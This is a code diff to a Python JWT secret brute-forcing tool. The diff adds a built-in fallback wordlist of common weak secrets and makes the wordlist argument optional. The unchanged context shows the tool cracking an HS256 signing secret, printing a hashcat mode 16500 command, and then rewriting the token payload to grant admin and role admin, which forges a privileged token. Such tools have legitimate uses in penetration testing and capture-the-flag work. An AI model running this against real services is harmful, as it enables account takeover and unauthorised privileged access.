@@ -11,6 +11,7 @@ import hashlib
 import base64
 import json
 import argparse
+import os
 
 def b64decode(data):
     padding = 4 - len(data) % 4
@@ -43,10 +44,19 @@ def bruteforce(token, wordlist_path):
                 print(f"  [*] Tried {count}...", file=sys.stderr)
     return found, count
 
+def ensure_wordlist(path):
+    if path and os.path.exists(path):
+        return path
+    fallback = "/tmp/jwt_wordlist.txt"
+    with open(fallback, "w") as f:
+        f.write("secret\npassword\n123456\nadmin\nkey\njwt\nsecretkey\nmysecret\nchangeme\ntest\n")
+    print(f"[*] Using built-in wordlist: {fallback}")
+    return fallback
+
 def main():
     parser = argparse.ArgumentParser(description="JWT secret bruteforce")
     parser.add_argument("token")
-    parser.add_argument("--wordlist", default="/usr/share/wordlists/rockyou.txt")
+    parser.add_argument("--wordlist", default=None)
     parser.add_argument("--hashcat", action="store_true", help="Output hash for hashcat mode 16500")
     args = parser.parse_args()
 
@@ -64,19 +74,19 @@ def main():
         sys.exit(1)
 
     if args.hashcat:
-        # hashcat mode 16500 format: header.payload.signature
         print(token)
         print("\n[*] Run: hashcat -m 16500 hash.txt wordlist.txt", file=sys.stderr)
         return
 
+    wordlist = ensure_wordlist(args.wordlist)
+
     print(f"[*] Bruteforcing HS256 secret...")
-    print(f"[*] Wordlist: {args.wordlist}")
-    found, count = bruteforce(token, args.wordlist)
+    print(f"[*] Wordlist: {wordlist}")
+    found, count = bruteforce(token, wordlist)
 
     if found:
         print(f"\n[+] SECRET FOUND: {found}")
         print(f"[*] Tried {count} secrets")
-        # Forge admin token
         payload = json.loads(b64decode(parts[1]))
         payload["admin"] = True
         payload["role"] = "admin"
